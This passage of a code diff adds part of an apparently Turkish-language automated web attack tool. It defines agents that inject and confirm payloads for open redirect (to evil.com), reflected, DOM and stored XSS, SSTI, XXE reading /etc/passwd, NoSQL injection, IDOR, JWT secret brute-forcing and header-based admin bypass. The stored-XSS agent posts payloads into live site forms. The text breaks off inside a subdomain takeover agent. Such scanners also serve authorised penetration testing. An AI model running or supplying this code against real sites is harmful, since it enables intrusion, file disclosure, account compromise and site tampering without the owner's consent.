+            bus.add_finding("Open Redirect","Medium",cand["url"],f"param={param}","Location: "+r.headers.get("location",""),exploited=True,confidence="kesin",
+                            how=bus.curl(point,param,"https://evil.com"),category="Redirect"); return True
+        return False
+
+class XSSAgent(Agent):
+    name="XSSAgent"; handles=["xss"]
+    PAYLOADS=['darkwpXSS"><svg/onload=alert(1)>',"darkwpXSS'><script>alert(1)</script>"]
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A10] XSSAgent"+C.W)
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys()):
+                if bus.stopping(): break
+                for pl in self.PAYLOADS:
+                    r,used=inject_waf(http,point,param,pl,bus)
+                    if r and pl in r.text:
+                        bus.add_candidate({"type":"xss","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"payload":used,"score":6}); break
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]; pl=cand["payload"]
+        r=inject(http,point,param,pl)
+        if r and pl in r.text:
+            bus.add_finding("Reflected XSS","Medium",cand["url"],f"param={param}","payload escape edilmeden dondu",exploited=True,confidence="kesin",
+                            how=bus.curl(point,param,pl),category="XSS"); return True
+        return False
+
+class DOMXSSAgent(Agent):
+    name="DOMXSSAgent"; handles=["domxss"]
+    PAY='"><img src=x onerror="window.__dwp_xss=1">'
+    def discover(self,bus,http):
+        if not bus.browser or not bus.browser.kind: return
+        bus.log(C.BOLD+f"\n[A11] DOMXSSAgent ({bus.browser.kind})"+C.W)
+        for point in bus.points[:6]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys())[:3]:
+                if bus.stopping(): break
+                data=dict(point["data"]); data[param]=self.PAY; url=point["url"]+"?"+urlencode(data)
+                res=bus.browser.check_marker(url)
+                if res: bus.add_candidate({"type":"domxss","url":point["url"],"param":param,"payload_url":url,"how":res,"score":8})
+    def exploit(self,cand,bus,http):
+        if not bus.browser or not bus.browser.kind: return False
+        res=bus.browser.check_marker(cand["payload_url"])
+        if res:
+            bus.add_finding("DOM XSS","High",cand["url"],f"param={cand['param']} ({cand['how']})","HEADLESS "+res,exploited=True,confidence="kesin",
+                            how=cand["payload_url"],category="XSS"); return True
+        return False
+
+class StoredXSSAgent(Agent):
+    name="StoredXSSAgent"; handles=["storedxss"]
+    PAY='darkwpSTORED"><img src=x onerror=window.__dwp_st=1>'
+    def discover(self,bus,http):
+        posts=[p for p in bus.points if p["method"].upper()=="POST"][:5]
+        if not posts: return
+        bus.log(C.BOLD+"\n[A12] StoredXSSAgent"+C.W)
+        for p in posts:
+            if bus.stopping(): break
+            d=dict(p["data"])
+            for k in list(d.keys())[:2]:
+                dd=dict(d); dd[k]=self.PAY; http.request(p["url"],"POST",data=dd)
+        for u in [bus.target]+sorted(bus.links)[:4]:
+            r=http.request(u)
+            if r and self.PAY in r.text: bus.add_candidate({"type":"storedxss","url":u,"score":7}); return
+    def exploit(self,cand,bus,http):
+        r=http.request(cand["url"])
+        if r and self.PAY in r.text:
+            bus.add_finding("Stored XSS (olasi)","High",cand["url"],"form uzerinden kalici yansidi",self.PAY[:60],exploited=True,confidence="olası",
+                            how="form submit + tekrar GET",category="XSS"); return True
+        return False
+
+class SSTIAgent(Agent):
+    name="SSTIAgent"; handles=["ssti"]
+    PAY=["{{7186*2}}","${7186*2}","<%= 7186*2 %>","#{7186*2}"]
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A13] SSTIAgent"+C.W)
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys()):
+                if bus.stopping(): break
+                for pl in self.PAY:
+                    r=inject(http,point,param,pl)
+                    if r and "14372" in r.text: bus.add_candidate({"type":"ssti","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"score":9}); break
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]
+        for pl in self.PAY+["{{7*'7'}}"]:
+            r=inject(http,point,param,pl)
+            if r and ("14372" in r.text or "7777777" in r.text):
+                bus.add_finding("SSTI","High",cand["url"],f"param={param}",pl+" -> degerlendirildi",exploited=True,confidence="kesin",
+                                how=bus.curl(point,param,pl),category="SSTI"); return True
+        return False
+
+class XXEAgent(Agent):
+    name="XXEAgent"; handles=["xxe"]
+    PAY='<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>'
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A14] XXEAgent"+C.W)
+        eps=set([bus.target])
+        for p in bus.points:
+            if p["method"].upper()=="POST": eps.add(p["url"])
+        for url in list(eps)[:6]:
+            if bus.stopping(): break
+            r=http.request(url,"POST",data=self.PAY,headers={"Content-Type":"application/xml"})
+            if r and "root:x:0:0:" in r.text: bus.add_candidate({"type":"xxe","url":url,"score":9})
+    def exploit(self,cand,bus,http):
+        r=http.request(cand["url"],"POST",data=self.PAY,headers={"Content-Type":"application/xml"})
+        if r and "root:x:0:0:" in r.text:
+            bus.add_finding("XXE","High",cand["url"],"XML external entity","file:///etc/passwd okundu",exploited=True,confidence="kesin",
+                            how="POST XML",category="XXE"); return True
+        return False
+
+class NoSQLAgent(Agent):
+    name="NoSQLAgent"; handles=["nosqli"]
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A15] NoSQLAgent"+C.W)
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys()):
+                if bus.stopping(): break
+                for pl in ["'","\"","{\"$ne\":null}"]:
+                    r=inject(http,point,param,pl)
+                    if r and any(e in r.text.lower() for e in MONGO_ERRS):
+                        bus.add_candidate({"type":"nosqli","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"payload":pl,"score":7}); return
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]
+        r=inject(http,point,param,cand["payload"])
+        if r and any(e in r.text.lower() for e in MONGO_ERRS):
+            bus.add_finding("NoSQL Injection","Medium",cand["url"],f"param={param}","Mongo hatasi",exploited=True,confidence="olası",
+                            how=bus.curl(point,param,cand["payload"]),category="NoSQL"); return True
+        return False
+
+class IDORAgent(Agent):
+    name="IDORAgent"; handles=["idor"]
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A16] IDORAgent"+C.W)
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param,val in list(point["data"].items()):
+                if bus.stopping(): break
+                if str(val).isdigit():
+                    d1=dict(point["data"]); d1[param]=str(int(val)+1)
+                    r1=http.request(point["url"],"GET",params=d1) if point["method"].upper()=="GET" else http.request(point["url"],"POST",data=d1)
+                    if r1 and r1.status_code==200:
+                        bus.add_candidate({"type":"idor","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"alt":str(int(val)+1),"score":5})
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]
+        base=inject(http,point,param,cand["data"][param]); alt=inject(http,point,param,cand["alt"])
+        if base and alt and alt.status_code==200 and ratio(base.text,alt.text)<0.9:
+            bus.add_finding("IDOR (olasi)","Medium",cand["url"],f"param={param} {cand['data'][param]}->{cand['alt']}","Farkli nesne",exploited=True,confidence="olası",
+                            how=bus.curl(point,param,cand["alt"]),category="IDOR"); return True
+        return False
+
+class JWTAgent(Agent):
+    name="JWTAgent"; handles=["jwt"]
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A17] JWTAgent"+C.W)
+        toks=set()
+        for u in [bus.target]+list(bus.links)[:5]:
+            r=http.request(u)
+            if r:
+                toks|=set(re.findall(r"eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]*",r.text))
+                for v in r.headers.values(): toks|=set(re.findall(r"eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]*",v))
+        for t in toks: bus.add_candidate({"type":"jwt","url":bus.target,"token":t,"score":6})
+    def exploit(self,cand,bus,http):
+        parts=cand["token"].split("."); hdr=b64d(parts[0]); pay=b64d(parts[1]) if len(parts)>1 else ""
+        si=(parts[0]+"."+parts[1]).encode() if len(parts)>1 else b""; sig=parts[2] if len(parts)>2 else ""; sec=None
+        for s in JWT_SECRETS:
+            for alg in ("sha256","sha1","sha384","sha512"):
+                try:
+                    if base64.urlsafe_b64encode(hmac.new(s.encode(),si,getattr(hashlib,alg)).digest()).rstrip(b"=").decode()==sig: sec=s; break
+                except Exception: pass
+            if sec: break
+        ev=f"header={hdr[:70]} payload={pay[:70]}"
+        if sec: bus.add_finding("JWT zayif secret","High",cand["url"],f"secret={sec}",ev,exploited=True,confidence="kesin",how="HMAC brute",category="JWT")
+        else:
+            alg_hdr=""
+            try: alg_hdr=json.loads(hdr).get("alg","")
+            except Exception: pass
+            bus.add_finding("JWT bulundu (analiz)","Low",cand["url"],"alg="+alg_hdr+" token="+cand["token"][:24],ev,exploited=False,how="decode",category="JWT")
+        return bool(sec)
+
+class AuthBypassAgent(Agent):
+    name="AuthBypassAgent"; handles=["authbypass"]
+    PROBE=["/admin","/administrator","/dashboard","/panel","/manager","/console"]
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A18] AuthBypassAgent"+C.W)
+        for p in self.PROBE:
+            url=urljoin(bus.target.split("?")[0].split("#")[0]+"/",p.lstrip("/")); base=http.request(url,allow_redirects=False)
+            if base and base.status_code in (401,403):
+                for h in ({"X-Forwarded-For":"127.0.0.1"},{"X-Original-URL":"/"},{"X-Rewrite-URL":"/"},{"X-Forwarded-Host":"localhost"}):
+                    r=http.request(url,headers=h,allow_redirects=False)
+                    if r and r.status_code==200: bus.add_candidate({"type":"authbypass","url":url,"header":h,"score":7}); break
+    def exploit(self,cand,bus,http):
+        r=http.request(cand["url"],headers=cand["header"],allow_redirects=False)
+        if r and r.status_code==200:
+            bus.add_finding("Auth Bypass (header)","High",cand["url"],str(cand["header"]),"403->200",exploited=True,confidence="kesin",
+                            how="Header ile erisim",category="Auth"); return True
+        return False
+
+class TakeoverAgent(Agent):
+    name="TakeoverAgent"; handles=["takeover"]
+    def discover(self,bus,http):
+        subs=[s for s in bus.data.get("subdomains",set()) if s!=bus.domain][:15]
+        if not subs: return
+        bus.log(C.BOLD+"\n[A19] TakeoverAgent"+C.W)
+        for sub in subs:
